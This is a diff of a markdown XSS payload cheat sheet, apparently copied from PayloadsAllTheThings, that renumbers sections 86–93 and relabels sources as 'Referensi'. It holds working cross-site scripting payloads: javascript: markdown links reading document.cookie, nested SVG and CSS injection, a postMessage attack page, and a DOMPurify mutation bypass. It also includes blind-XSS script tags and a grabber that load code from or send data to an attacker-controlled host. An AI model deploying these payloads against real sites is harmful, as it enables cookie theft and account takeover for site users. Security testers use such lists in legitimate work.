 </svg>
 ```
 
-Including a remote SVG fragment in a SVG works but won't trigger the XSS embedded in the remote SVG element because it's impossible to add vulnerable attribute on a polygon/rect/etc since the
-style
-attribute is no longer a vector on modern browsers. Author: noraj.
+Including a remote SVG fragment in a SVG works but won't trigger the XSS embedded in the remote SVG element because it's impossible to add vulnerable attribute on a polygon/rect/etc since the `style` attribute is no longer a vector on modern browsers. Author: noraj.
 
 SVG 1.x (xlink:href)
 
-html / xml
-3 lines
-Copy
-
-```
+```html
 <svg width="200" height="200" xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink">
   <use xlink:href="http://10.10.10.10:9999/red_lightning_xss_full.svg#lightning"/>
 </svg>
@@ -2176,11 +1997,7 @@ Copy
 
 However, including svg tags in SVG documents works and allows XSS execution from sub-SVGs. Codename: french flag. Author: noraj.
 
-html / xml
-10 lines
-Copy
-
-```
+```html
 <svg xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink">
   <svg x="10">
     <rect x="10" y="10" height="100" width="100" style="fill: #002654"/>
@@ -2193,32 +2010,28 @@ Copy
 </svg>
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/README.md#nesting-svg-and-xss
 
-## XSS in Files > XSS in Markdown
+---
 
-c#
-4 lines
-Copy
+## 86. XSS in Files > XSS in Markdown
 
-```
+```c#
 [a](javascript:prompt(document.cookie))
 [a](j a v a s c r i p t:prompt(document.cookie))
 [a](data:text/html;base64,PHNjcmlwdD5hbGVydCgnWFNTJyk8L3NjcmlwdD4K)
 [a](javascript:window.onerror=alert;throw%201)
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/README.md#xss-in-markdown
 
-## XSS in Files > XSS in CSS
+---
 
-html
-14 lines
-Copy
+## 87. XSS in Files > XSS in CSS
 
-```
+```html
 <!DOCTYPE html>
 <html>
 <head>
@@ -2235,18 +2048,16 @@ div  {
 </html>
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/README.md#xss-in-css
 
-## XSS in PostMessage
+---
+
+## 88. XSS in PostMessage
 
 > If the target origin is asterisk * the message can be sent to any domain has reference to the child page.
 
-html
-20 lines
-Copy
-
-```
+```html
 <html>
 <body>
     <input type=button value="Click Me" id="btn">
@@ -2269,104 +2080,99 @@ document.getElementById('btn').onclick = function(e){
 </html>
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/README.md#xss-in-postmessage
 
-## Blind XSS > XSS Hunter
+---
+
+## 89. Blind XSS > XSS Hunter
 
 > XSS Hunter allows you to find all kinds of cross-site scripting vulnerabilities, including the often-missed blind XSS. The service works by hosting specialized XSS probes which, upon firing, scan the page and send information about the vulnerable page to the XSS Hunter service.
 
-XSS Hunter is deprecated, it was available at
-https://xsshunter.com
-.
+XSS Hunter is deprecated, it was available at [https://xsshunter.com](https://web.archive.org/web/20180528161032/https://xsshunter.com/features).
 
 You can set up an alternative version.
 
-- Self-hosted version from mandatoryprogrammer/xsshunter-express
-- Hosted on xsshunter.trufflesecurity.com
+- Self-hosted version from [mandatoryprogrammer/xsshunter-express](https://github.com/mandatoryprogrammer/xsshunter-express)
+- Hosted on [xsshunter.trufflesecurity.com](https://xsshunter.trufflesecurity.com/)
 
-html / xml
-3 lines
-Copy
-
-```
+```html
 "><script src="https://js.rip/[ATTACKER.DOMAIN.TLD]"></script>
 "><script src=//[ATTACKER.DOMAIN.TLD]></script>
 <script>$.getScript("//[ATTACKER.DOMAIN.TLD]")</script>
 ```
 
-Sources:
+**Referensi:**
 - https://web.archive.org/web/20180528161032/https://xsshunter.com/features
 - https://github.com/mandatoryprogrammer/xsshunter-express
 - https://xsshunter.trufflesecurity.com/
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/README.md#xss-hunter
 
-## Blind XSS > Other Blind XSS tools
+---
 
-- Netflix-Skunkworks/sleepy-puppy - Sleepy Puppy XSS Payload Management Framework
-- LewisArdern/bXSS - bXSS is a utility which can be used by bug hunters and organizations to identify Blind Cross-Site Scripting.
-- ssl/ezXSS - ezXSS is an easy way for penetration testers and bug bounty hunters to test (blind) Cross Site Scripting.
+## 90. Blind XSS > Other Blind XSS tools
 
-Sources:
+- [Netflix-Skunkworks/sleepy-puppy](https://github.com/Netflix-Skunkworks/sleepy-puppy) - Sleepy Puppy XSS Payload Management Framework
+- [LewisArdern/bXSS](https://github.com/LewisArdern/bXSS) - bXSS is a utility which can be used by bug hunters and organizations to identify Blind Cross-Site Scripting.
+- [ssl/ezXSS](https://github.com/ssl/ezXSS) - ezXSS is an easy way for penetration testers and bug bounty hunters to test (blind) Cross Site Scripting.
+
+**Referensi:**
 - https://github.com/Netflix-Skunkworks/sleepy-puppy
 - https://github.com/LewisArdern/bXSS
 - https://github.com/ssl/ezXSS
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/README.md#other-blind-xss-tools
 
-## Blind XSS > Blind XSS endpoint
+---
+
+## 91. Blind XSS > Blind XSS endpoint
 
 - Contact forms
 - Ticket support
-- Referer Header Custom Site Analytics Administrative Panel logs
-- User Agent Custom Site Analytics Administrative Panel logs
-- Comment Box Administrative Panel
+- Referer Header
+  - Custom Site Analytics
+  - Administrative Panel logs
+- User Agent
+  - Custom Site Analytics
+  - Administrative Panel logs
+- Comment Box
+  - Administrative Panel
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/README.md#blind-xss-endpoint
 
-## Blind XSS > Tips
+---
 
-You can use a
-data grabber for XSS
-and a one-line HTTP server to confirm the existence of a blind XSS before deploying a heavy blind-XSS testing tool.
+## 92. Blind XSS > Tips
+
+You can use a data grabber for XSS and a one-line HTTP server to confirm the existence of a blind XSS before deploying a heavy blind-XSS testing tool.
 
 Eg. payload
 
-html
-Copy
-
-```
+```html
 <script>document.location='http://[ATTACKER.DOMAIN.TLD]/XSS/grabber.php?c='+document.domain</script>
 ```
 
 Eg. one-line HTTP server:
 
-ps1
-Copy
-
-```
+```shell
 ruby -run -ehttpd . -p8080
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/README.md#tips
 
-## Mutated XSS
+---
+
+## 93. Mutated XSS
 
 Use browsers quirks to recreate some HTML tags.
 
-Example
-: Mutated XSS from Masato Kinugawa, used against
-cure53/DOMPurify
-component on Google Search.
+**Example**: Mutated XSS from Masato Kinugawa, used against [cure53/DOMPurify](https://github.com/cure53/DOMPurify) component on Google Search.
 
-javascript
-Copy
-
-```
+```javascript
 <noscript><p title="</noscript><img src=x onerror=alert(1)>">
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/cure53/DOMPurify
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/README.md#mutated-xss
